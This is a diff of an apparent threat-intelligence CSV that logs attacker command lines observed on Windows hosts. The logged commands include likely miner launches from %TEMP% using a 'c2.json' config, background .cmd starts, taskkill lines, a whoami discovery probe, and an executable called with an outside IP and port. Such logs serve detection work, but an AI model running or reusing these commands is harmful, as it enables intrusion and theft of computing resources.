 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w3582b.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w37576.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w38092.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w39a85.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w3caa6.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -7088,6 +7093,7 @@ C:\Windows\Temp\dt_mcb.exe 192.3.73.153 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORoz
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w8a307.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w8b201.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w8c4a6.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w91dec.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w94f85.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w98b80.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa1d85.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -7490,7 +7496,6 @@ set /a 907*466&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w12a85.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w13dfd.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w1e46c.cmd""",other,1,1,2026-12-26,2026-12-26,canned
-"start """" /b ""%TEMP%\w20979.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w222a1.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w24787.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w2625d.cmd""",other,1,1,2026-12-26,2026-12-26,canned
@@ -7500,9 +7505,9 @@ set /a 907*466&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w35696.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w3582b.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w36120.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\w37576.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w38092.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w3d6f5.cmd""",other,1,1,2026-12-27,2026-12-27,canned
-"start """" /b ""%TEMP%\w3dfea.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w42fae.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w430ad.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w4a619.cmd""",other,1,1,2026-12-23,2026-12-23,canned
@@ -7525,6 +7530,7 @@ set /a 907*466&whoami,discovery,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w867ad.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w887a5.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w8b201.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\w91dec.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\w98b80.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\wa47f4.cmd""",other,1,1,2026-12-27,2026-12-27,canned
 "start """" /b ""%TEMP%\wa7756.cmd""",other,1,1,2026-12-26,2026-12-26,canned
@@ -7561,12 +7567,14 @@ taskkill /f /im w0edba.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w1a806.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w1c6b7.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w1c982.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
+taskkill /f /im w20979.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w26502.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w2c13d.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w350f8.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w3521b.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w39a85.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w3caa6.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
+taskkill /f /im w3dfea.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w500b0.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w51361.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w5976f.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
